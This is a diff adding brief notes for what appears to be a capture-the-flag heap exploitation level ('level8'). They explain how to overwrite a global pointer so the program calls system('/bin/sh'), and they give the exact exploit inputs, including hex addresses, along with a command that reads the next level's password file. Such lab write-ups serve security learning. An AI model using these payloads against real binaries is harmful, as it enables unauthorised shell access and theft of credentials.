@@ -1,0 +1,22 @@
+Heap pointer logic: trigger the binary to call logic successfully 
+and reveal the contents of /home/user/level9/.pass
+
+*uses two global pointers: auth and service
+*program writes *(auth + 8) 8 bytes to memory
+*Set service to a non-null value to pass the check
+*Trigger login, which will call system(auth)
+ which spawns the bash
+ auth A 
+ service
+ login
+
+clues
+strings ./level8
+
+./level8
+auth /bin/shAAAAAAAA\xa8\x97\x04\x08
+service \x80\x84\x04\x08
+login
+
+
+cat /home/user/level9/.pass
